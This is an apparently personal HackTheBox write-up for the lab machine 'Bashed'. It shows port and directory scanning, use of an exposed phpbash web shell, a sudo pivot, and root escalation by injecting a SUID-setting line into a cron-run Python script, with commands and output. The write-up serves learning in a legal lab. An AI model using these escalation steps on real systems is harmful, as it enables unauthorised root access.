@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/bashed.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] Bashed - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-easy">easy</span>
+                    <span class="article-cat">· linux / web</span>
+                </div>
+
+                <h1>Bashed</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">Bashed</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">exposed phpbash web shell in /dev</span>
+                    <span class="tag">sudo -u scriptmanager (NOPASSWD: ALL)</span>
+                    <span class="tag">root cron running writable /scripts/*.py</span>
+                    <span class="tag">suid bash via cron</span>
+                </div>
+
+                <img src="../../images/hackthebox/bashed/index.png" alt="Bashed Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+
+                <h2>Recon</h2>
+
+                <p>Starting with <code>nmap</code>. The only open port is Apache on 80, serving a page titled <strong>Arrexel's Development Site</strong>.</p>
+
+                <pre><code>[bashed] nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- 10.129.109.185
+# Nmap 7.98 scan initiated Tue Dec  1 10:39:40 2026 as: nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- 10.129.109.185
+Nmap scan report for 10.129.109.185
+Host is up (0.16s latency).
+Not shown: 65534 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+80/tcp open  http    Apache httpd 2.4.18 ((Ubuntu))
+|_http-title: Arrexel's Development Site
+| http-methods:
+|_  Supported Methods: OPTIONS GET HEAD POST
+|_http-server-header: Apache/2.4.18 (Ubuntu)
+|_http-favicon: Unknown favicon MD5: 6AA5034A553DFA77C3B2C7B4C26CF870
+
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Tue Dec  1 10:40:24 2026 -- 1 IP address (1 host up) scanned in 44.29 seconds</code></pre>
+
+                <p>The site is about <a href="https://github.com/Arrexel/phpbash">phpbash</a>, a project by the same author. phpbash is a standalone, semi-interactive web shell packed into a single PHP file. Opening it in a browser draws a terminal-like page; every command typed there is sent back to the same PHP file in a POST request, executed on the server with <code>shell_exec()</code>, and the output is printed in the page. It also tracks the current directory between commands so <code>cd</code> behaves the way you expect. It exists for pentests where a normal reverse shell is not possible, which also means that anyone who finds a copy left on a web server gets command execution as the web server user.</p>
+
+                <p>So the question is whether a copy of it is lying around on this server. Directory fuzzing finds a handful of folders, and <code>/dev</code> is the one that stands out:</p>
+
+                <pre><code>[bashed] ffuf -u 'http://10.129.109.185/FUZZ' -mc all -t 100 -w /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-words-lowercase.txt -fw 24,22
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://10.129.109.185/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-words-lowercase.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 100
+ :: Matcher          : Response status: all
+ :: Filter           : Response words: 24,22
+________________________________________________
+
+images                  [Status: 301, Size: 317, Words: 20, Lines: 10, Duration: 169ms]
+js                      [Status: 301, Size: 313, Words: 20, Lines: 10, Duration: 169ms]
+css                     [Status: 301, Size: 314, Words: 20, Lines: 10, Duration: 170ms]
+uploads                 [Status: 301, Size: 318, Words: 20, Lines: 10, Duration: 171ms]
+php                     [Status: 301, Size: 314, Words: 20, Lines: 10, Duration: 163ms]
+dev                     [Status: 301, Size: 314, Words: 20, Lines: 10, Duration: 164ms]
+fonts                   [Status: 301, Size: 316, Words: 20, Lines: 10, Duration: 167ms]
+.                       [Status: 200, Size: 7743, Words: 2956, Lines: 162, Duration: 167ms]</code></pre>
+
+                <h2>Foothold: phpbash in /dev</h2>
+
+                <p><code>/dev</code> has the shell itself at <strong>http://10.129.109.185/dev/phpbash.php</strong>. No authentication, nothing to exploit: the developer left his own web shell on the server, and loading it gives a terminal as <code>www-data</code>.</p>
+
+                <h2>Privilege Escalation</h2>
+
+                <h3>www-data to scriptmanager: sudo</h3>
+
+                <p>The first thing to check from the web shell is <code>sudo -l</code>:</p>
+
+                <pre><code>www-data@bashed:/var/www# sudo -l
+Matching Defaults entries for www-data on bashed:
+env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User www-data may run the following commands on bashed:
+(scriptmanager : scriptmanager) NOPASSWD: ALL</code></pre>
+
+                <p>The <code>(scriptmanager : scriptmanager)</code> part is the user and group <code>www-data</code> is allowed to run as, and <code>NOPASSWD: ALL</code> means any command, without a password (<a href="https://security.stackexchange.com/questions/179407/what-does-this-sudo-l-output-mean-and-can-this-be-priv-escalated">this answer</a> breaks the syntax down). So <code>www-data</code> can simply be <code>scriptmanager</code>:</p>
+
+                <pre><code>www-data@bashed:/var/www$ sudo -u scriptmanager /bin/bash
+scriptmanager@bashed:/var/www$ id
+uid=1001(scriptmanager) gid=1001(scriptmanager) groups=1001(scriptmanager)</code></pre>
+
+                <p>The user flag is in <code>/home/arrexel/</code> and readable from here.</p>
+
+                <h3>scriptmanager to root: a cron that runs scriptmanager's files</h3>
+
+                <p>Watching processes with <code>pspy</code> shows a root cron job that, every minute, goes into <code>/scripts</code> and runs every <code>.py</code> file in it with <code>python</code>:</p>
+
+                <pre><code>2026/12/01 05:52:47 CMD: UID=0     PID=1      | /sbin/init noprompt
+2026/12/01 05:52:55 CMD: UID=0     PID=1389   |
+2026/12/01 05:52:55 CMD: UID=0     PID=1388   | /bin/systemd-tmpfiles --clean
+2026/12/01 05:52:55 CMD: UID=0     PID=1390   |
+2026/12/01 05:52:55 CMD: UID=0     PID=1391   |
+2026/12/01 05:53:01 CMD: UID=0     PID=1395   | python test.py
+2026/12/01 05:53:01 CMD: UID=0     PID=1394   | /bin/sh -c cd /scripts; for f in *.py; do python "$f"; done
+2026/12/01 05:53:01 CMD: UID=0     PID=1393   | /usr/sbin/CRON -f</code></pre>
+
+                <p>The directory belongs to <code>scriptmanager</code> (and its <code>drwxrwxr--</code> mode gives other users like <code>www-data</code> no execute bit, so they cannot enter it or touch its files, which is why the pivot to <code>scriptmanager</code> matters). <code>test.py</code> is owned by <code>scriptmanager</code>, while <code>test.txt</code>, the file it writes, is owned by root with a fresh timestamp. That confirms root is the one executing a file I control.</p>
+
+                <pre><code>scriptmanager@bashed:/tmp$ ls -la /scripts
+total 16
+drwxrwxr--  2 scriptmanager scriptmanager 4096 Jun  2  2022 .
+drwxr-xr-x 23 root          root          4096 Jun  2  2022 ..
+-rw-r--r--  1 scriptmanager scriptmanager   58 Dec  4  2017 test.py
+-rw-r--r--  1 root          root            12 Dec  1 05:54 test.txt
+
+scriptmanager@bashed:/scripts$ cat test.py
+f = open("test.txt", "w")
+f.write("testing 123!")
+f.close</code></pre>
+
+                <p>I add two lines to <code>test.py</code> that set the SUID bit on <code>/bin/bash</code> and keep the original behaviour below them:</p>
+
+                <pre><code>scriptmanager@bashed:/scripts$ cat test.py
+import os
+os.system('chmod u+s /bin/bash')
+f = open("test.txt", "w")
+f.write("testing 123!")
+f.close
+
+scriptmanager@bashed:/scripts$ ls -la /bin/bash
+-rwxr-xr-x 1 root root 1037528 Jun 24  2016 /bin/bash
+scriptmanager@bashed:/scripts$
+scriptmanager@bashed:/scripts$
+scriptmanager@bashed:/scripts$</code></pre>
+
+                <p>After the next cron tick the bit is there, and <code>bash -p</code> keeps the root euid instead of dropping it:</p>
+
+                <pre><code>scriptmanager@bashed:/scripts$ ls -la /bin/bash
+-rwsr-xr-x 1 root root 1037528 Jun 24  2016 /bin/bash
+
+scriptmanager@bashed:/scripts$ bash -p
+bash-4.3# id
+uid=1001(scriptmanager) gid=1001(scriptmanager) euid=0(root) groups=1001(scriptmanager)</code></pre>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // Bashed</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
